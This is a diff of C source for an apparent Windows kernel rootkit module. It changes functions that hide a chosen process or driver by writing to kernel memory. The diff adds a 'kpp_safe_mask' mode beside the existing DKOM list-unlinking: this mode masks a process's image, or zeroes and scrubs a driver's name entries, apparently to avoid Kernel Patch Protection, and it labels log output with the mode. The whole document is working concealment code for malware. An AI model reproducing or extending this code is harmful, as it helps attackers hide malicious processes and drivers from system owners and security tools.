@@ -155,6 +155,24 @@ int ft_hide_process(ft_ctx* c, uint32_t pid) {
         ft_err(c, "hide_proc_notfound", "\"pid\":%u", pid);
         return FT_E_TARGET;
     }
+    if (!c->dkom) {
+        if (c->dry_run) {
+            ft_ok(c, "hide_proc_dryrun",
+                  "\"pid\":%u,\"eproc\":\"0x%llx\",\"mode\":\"kpp_safe_mask\"",
+                  pid, (unsigned long long)eproc);
+            return FT_OK;
+        }
+        if (!ft_proc_mask_image(c, eproc)) {
+            ft_err(c, "hide_proc_mask_failed", "\"pid\":%u", pid);
+            return FT_E_VERIFY;
+        }
+        ft_sb_init(&f);
+        ft_sb_addf(&f, "\"pid\":%u,\"eproc\":\"0x%llx\",\"mode\":\"kpp_safe_mask\"",
+                   pid, (unsigned long long)eproc);
+        ft_ok(c, "hide_proc", f.buf);
+        ft_sb_free(&f);
+        return FT_OK;
+    }
     entry = eproc + c->ep_links_off;
 
     if (ft_km_read64(c, entry, &flink) != FTR_VAL ||
@@ -190,7 +208,8 @@ int ft_hide_process(ft_ctx* c, uint32_t pid) {
     }
 
     if (c->dry_run) {
-        ft_ok(c, "hide_proc_dryrun", "\"pid\":%u,\"eproc\":\"0x%llx\"",
+        ft_ok(c, "hide_proc_dryrun",
+              "\"pid\":%u,\"eproc\":\"0x%llx\",\"mode\":\"dkom_unlink\"",
               pid, (unsigned long long)eproc);
         return FT_OK;
     }
@@ -207,7 +226,7 @@ int ft_hide_process(ft_ctx* c, uint32_t pid) {
     }
 
     ft_sb_init(&f);
-    ft_sb_addf(&f, "\"pid\":%u,\"eproc\":\"0x%llx\",\"flink\":\"0x%llx\",\"blink\":\"0x%llx\"",
+    ft_sb_addf(&f, "\"pid\":%u,\"eproc\":\"0x%llx\",\"flink\":\"0x%llx\",\"blink\":\"0x%llx\",\"mode\":\"dkom_unlink\"",
                pid, (unsigned long long)eproc, (unsigned long long)flink,
                (unsigned long long)blink);
     ft_ok(c, "hide_proc", f.buf);
@@ -341,9 +360,29 @@ int ft_hide_driver(ft_ctx* c, const char* name) {
 
     if (c->dry_run) {
         ft_ok(c, "hide_drv_dryrun",
-              "\"name\":\"%s\",\"entry\":\"0x%llx\",\"base\":\"0x%llx\",\"size\":%llu",
+              "\"name\":\"%s\",\"entry\":\"0x%llx\",\"base\":\"0x%llx\",\"size\":%llu,\"mode\":\"%s\"",
               name, (unsigned long long)entry, (unsigned long long)base,
-              (unsigned long long)size);
+              (unsigned long long)size, c->dkom ? "dkom_unlink" : "kpp_safe_mask");
+        return FT_OK;
+    }
+
+    if (!c->dkom) {
+        ft_scrub_ustr(c, entry + KLDR_FULLNAME);
+        ft_scrub_ustr(c, entry + KLDR_BASENAME);
+        if (ft_km_write64(c, entry + KLDR_FULLNAME, 0) != 1 ||
+            ft_km_write64(c, entry + KLDR_FULLNAME + 8, 0) != 1 ||
+            ft_km_write64(c, entry + KLDR_BASENAME, 0) != 1 ||
+            ft_km_write64(c, entry + KLDR_BASENAME + 8, 0) != 1) {
+            ft_err(c, "hide_drv_scrub_failed", "\"name\":\"%s\"", name);
+            return FT_E_VERIFY;
+        }
+        ft_info(c, "hide_drv_name_masked", "\"name\":\"%s\"", name);
+        ft_sb_init(&f);
+        ft_sb_addf(&f, "\"name\":\"%s\",\"entry\":\"0x%llx\",\"base\":\"0x%llx\",\"size\":%llu,\"mode\":\"kpp_safe_mask\"",
+                   name, (unsigned long long)entry, (unsigned long long)base,
+                   (unsigned long long)size);
+        ft_ok(c, "hide_drv", f.buf);
+        ft_sb_free(&f);
         return FT_OK;
     }
 
@@ -353,7 +392,7 @@ int ft_hide_driver(ft_ctx* c, const char* name) {
         return FT_E_VERIFY;
     }
 
-    ft_info(c, "hide_drv_inload_only", "\"name\":\"%s\"", name);
+    ft_info(c, "hide_drv_unlinked", "\"name\":\"%s\"", name);
 
     ft_scrub_ustr(c, entry + KLDR_FULLNAME);
     ft_scrub_ustr(c, entry + KLDR_BASENAME);
@@ -375,7 +414,7 @@ int ft_hide_driver(ft_ctx* c, const char* name) {
     }
 
     ft_sb_init(&f);
-    ft_sb_addf(&f, "\"name\":\"%s\",\"entry\":\"0x%llx\",\"base\":\"0x%llx\",\"size\":%llu",
+    ft_sb_addf(&f, "\"name\":\"%s\",\"entry\":\"0x%llx\",\"base\":\"0x%llx\",\"size\":%llu,\"mode\":\"dkom_unlink\"",
                name, (unsigned long long)entry, (unsigned long long)base,
                (unsigned long long)size);
     ft_ok(c, "hide_drv", f.buf);
